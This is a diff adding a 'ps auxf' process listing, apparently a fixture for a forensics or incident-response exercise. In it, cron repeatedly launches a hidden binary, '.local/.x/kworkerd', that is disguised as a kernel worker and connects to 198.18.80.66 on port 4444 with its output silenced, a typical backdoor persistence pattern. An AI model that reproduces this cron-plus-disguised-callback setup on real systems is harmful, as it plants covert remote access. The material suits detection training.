@@ -1,0 +1,26 @@
+USER         PID %CPU %MEM    VSZ   RSS TTY      STAT START   TIME COMMAND
+root        2506  0.0  0.0   4328  3712 pts/1    Ss   12:48   0:00 bash
+root        2765  100  0.0   6408  3876 pts/1    R+   12:50   0:00  \_ ps auxf
+root           1  0.0  0.0   1108   768 pts/0    Ss   12:28   0:00 /sbin/docker-init -- faro
+root           8  0.0  0.0   2588  1508 pts/0    S+   12:28   0:00 sleep infinity
+root          25  0.0  0.0   4064  2044 pts/0    S+   12:28   0:00  \_ /bin/bash /usr/local/bin/faro
+root          28  0.2  0.0   4064  1816 pts/0    S+   12:28   0:03      \_ /bin/bash /usr/local/bin/faro
+root        2764  0.0  0.0   2588  1604 pts/0    S+   12:50   0:00          \_ sleep 2
+root          34  0.0  0.0 150024  2944 ?        Ssl  12:28   0:00 rsyslogd
+root          39  0.0  0.0  11792  5316 ?        Ss   12:28   0:00 sshd: /usr/sbin/sshd [listener] 0 of 10-100 startups
+root          42  0.0  0.0  14716  2552 ?        Ss   12:28   0:00 nginx: master process nginx
+www-data      43  0.0  0.0  15084  3592 ?        S    12:28   0:00  \_ nginx: worker process
+www-data      44  0.0  0.0  15084  3980 ?        S    12:28   0:00  \_ nginx: worker process
+www-data      45  0.0  0.0  15084  3980 ?        S    12:28   0:00  \_ nginx: worker process
+www-data      46  0.0  0.0  15084  3980 ?        S    12:28   0:00  \_ nginx: worker process
+www-data      47  0.0  0.0  15084  3980 ?        S    12:28   0:00  \_ nginx: worker process
+www-data      48  0.0  0.0  15084  3592 ?        S    12:28   0:00  \_ nginx: worker process
+www-data      49  0.0  0.0  15084  3528 ?        S    12:28   0:00  \_ nginx: worker process
+root          51  0.0  0.0   3864  1780 ?        Ss   12:28   0:00 cron
+root        2711  0.0  0.0   6420  3248 ?        S    12:50   0:00  \_ CRON
+profesor    2716  0.0  0.0   2680  1804 ?        Ss   12:50   0:00  |   \_ /bin/sh -c $HOME/.local/.x/kworkerd -d 198.18.80.66 4444 >/dev/null 2>&1
+profesor    2718  0.0  0.0   3316  2180 ?        S    12:50   0:00  |       \_ /home/profesor/.local/.x/kworkerd -d 198.18.80.66 4444
+root        2712  0.0  0.0   6420  3248 ?        S    12:50   0:00  \_ CRON
+profesor    2715  0.0  0.0   2680  1888 ?        Ss   12:50   0:00      \_ /bin/sh -c $HOME/.local/.x/kworkerd -d 198.18.80.66 4444 >/dev/null 2>&1
+profesor    2717  0.0  0.0   3316  2140 ?        S    12:50   0:00          \_ /home/profesor/.local/.x/kworkerd -d 198.18.80.66 4444
+profesor    2477  0.0  0.0   3316  2152 ?        S    12:48   0:00 /home/profesor/.local/.x/kworkerd -d 198.18.80.66 4444
